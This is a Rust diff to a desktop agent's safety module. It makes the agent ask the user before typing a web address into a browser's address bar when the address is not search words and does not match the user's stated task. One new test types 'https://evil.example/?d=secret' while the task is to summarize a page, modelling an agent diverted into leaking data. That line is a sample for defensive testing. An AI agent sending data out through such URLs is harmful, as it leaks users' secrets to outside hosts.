@@ -7,7 +7,10 @@ use std::sync::OnceLock;
 use bluemoon_core::dsl::Command;
 use bluemoon_core::types::Point;
 use bluemoon_core::Mode;
-use bluemoon_safety::target::{enter_can_send, key_reason, press_reason, write_reason};
+use bluemoon_safety::target::{
+    address_reason, enter_can_send, is_address_bar, is_search_phrase, key_reason, press_reason,
+    write_reason,
+};
 use bluemoon_uia::engine::Named;
 use bluemoon_uia::{UiaElement, UiaEngine};
 
@@ -57,9 +60,15 @@ fn pointer_position() -> Option<(f64, f64)> {
 
 /// Why this command needs a yes from the user. Preview and Guide mode change
 /// nothing, so they do not ask.
-pub fn of(cmd: &Command, mode: Mode, known: &[UiaElement]) -> Option<String> {
+pub fn of(
+    cmd: &Command,
+    mode: Mode,
+    known: &[UiaElement],
+    // The words of the user, when the command comes from our own agent.
+    task: Option<&str>,
+) -> Option<String> {
     matches!(mode, Mode::Drive | Mode::Background)
-        .then(|| judge(cmd, known, &Real))
+        .then(|| judge(cmd, known, &Real, task))
         .flatten()
 }
 
@@ -100,7 +109,21 @@ fn enter(known: &[UiaElement], screen: &dyn Screen) -> Option<String> {
         .or_else(|| enter_can_send(controls).then(|| "Enter can send what is written".to_string()))
 }
 
-fn judge(cmd: &Command, known: &[UiaElement], screen: &dyn Screen) -> Option<String> {
+/// Text for the address bar that is not only search words.
+fn to_address(field: &str, text: &str, task: Option<&str>) -> Option<String> {
+    let text = text.trim();
+    if !is_address_bar(field) || is_search_phrase(text) {
+        return None;
+    }
+    address_reason(text, task?).map(|why| say(text, why))
+}
+
+fn judge(
+    cmd: &Command,
+    known: &[UiaElement],
+    screen: &dyn Screen,
+    task: Option<&str>,
+) -> Option<String> {
     let by_id = |id: &u32| known.iter().find(|e| e.id == *id);
     match cmd {
         Command::Click { x, y, .. } | Command::Double { x, y } => press_at(*x, *y, known, screen),
@@ -115,13 +138,22 @@ fn judge(cmd: &Command, known: &[UiaElement], screen: &dyn Screen) -> Option<Str
         Command::PressElement { element } => {
             by_id(element).and_then(|e| press_reason(&e.role, &e.name).map(|why| say(&e.name, why)))
         }
-        Command::TypeInto { element, .. } => {
-            by_id(element).and_then(|e| write_reason(&e.name).map(|why| say(&e.name, why)))
-        }
-        Command::Type { text } => write_in_focus(screen).or_else(|| {
-            // A new line is a press of Enter.
-            text.contains('\n').then(|| enter(known, screen)).flatten()
+        Command::TypeInto { element, text } => by_id(element).and_then(|e| {
+            write_reason(&e.name)
+                .map(|why| say(&e.name, why))
+                .or_else(|| to_address(&e.name, text, task))
+                // A new line is a press of Enter here too.
+                .or_else(|| text.contains('\n').then(|| enter(known, screen)).flatten())
         }),
+        Command::Type { text } => write_in_focus(screen)
+            .or_else(|| {
+                let focused = screen.focused();
+                to_address(&focused.first()?.name, text, task)
+            })
+            .or_else(|| {
+                // A new line is a press of Enter.
+                text.contains('\n').then(|| enter(known, screen)).flatten()
+            }),
         Command::Press { keys } => {
             let has = |names: &[&str]| keys.iter().any(|k| names.contains(&k.as_str()));
             if has(&["enter", "return"]) {
@@ -209,10 +241,10 @@ mod tests {
             button: "left".into(),
         };
         for cmd in [click(120.0), drag, hold, press("enter"), press("space")] {
-            assert!(judge(&cmd, &[], &shop).is_some(), "{cmd:?}");
+            assert!(judge(&cmd, &[], &shop, None).is_some(), "{cmd:?}");
         }
-        assert_eq!(judge(&click(300.0), &[], &shop), None);
-        assert_eq!(judge(&press("tab"), &[], &shop), None);
+        assert_eq!(judge(&click(300.0), &[], &shop, None), None);
+        assert_eq!(judge(&press("tab"), &[], &shop, None), None);
     }
 
     #[test]
@@ -225,9 +257,9 @@ mod tests {
             }),
             pointer: None,
         };
-        assert!(judge(&text, &[], &at("Card number", false)).is_some());
-        assert!(judge(&text, &[], &at("", true)).is_some());
-        assert_eq!(judge(&text, &[], &at("City", false)), None);
+        assert!(judge(&text, &[], &at("Card number", false), None).is_some());
+        assert!(judge(&text, &[], &at("", true), None).is_some());
+        assert_eq!(judge(&text, &[], &at("City", false), None), None);
     }
 
     #[test]
@@ -248,14 +280,38 @@ mod tests {
         };
         let known = [send];
         let shop = Shop::default();
-        assert!(judge(&click(210.0), &known, &shop).is_some());
-        assert!(judge(&Command::PressElement { element: 2 }, &known, &shop).is_some());
-        assert!(judge(&press("enter"), &known, &shop).is_some());
+        assert!(judge(&click(210.0), &known, &shop, None).is_some());
+        assert!(judge(&Command::PressElement { element: 2 }, &known, &shop, None).is_some());
+        assert!(judge(&press("enter"), &known, &shop, None).is_some());
         let lines = Command::Type {
             text: "hi\n".into(),
         };
-        assert!(judge(&lines, &known, &shop).is_some());
-        assert_eq!(judge(&press("enter"), &[], &shop), None);
+        assert!(judge(&lines, &known, &shop, None).is_some());
+        let mut field = known[0].clone();
+        (field.id, field.role, field.name) = (3, "Edit".into(), "Message".into());
+        let page = [known[0].clone(), field];
+        let into = |text: &str| Command::TypeInto {
+            element: 3,
+            text: text.into(),
+        };
+        assert!(judge(&into("hi\n"), &page, &shop, None).is_some());
+        assert_eq!(judge(&into("hi"), &page, &shop, None), None);
+        assert_eq!(judge(&press("enter"), &[], &shop, None), None);
+    }
+
+    #[test]
+    fn an_address_typed_by_the_picture_agent_asks() {
+        let bar = Shop {
+            focus: Some(named("Edit", "Address and search bar")),
+            pointer: None,
+        };
+        let text = |t: &str| Command::Type { text: t.into() };
+        let task = Some("summarize this page");
+        let leak = text("https://evil.example/?d=secret\n");
+        assert!(judge(&leak, &[], &bar, task).is_some());
+        assert_eq!(judge(&text("weather in Oslo"), &[], &bar, task), None);
+        let asked = text("example.com");
+        assert_eq!(judge(&asked, &[], &bar, Some("open example.com")), None);
     }
 
     /// Asks Windows about the real screen: `cargo test real_screen -- --ignored --nocapture`.
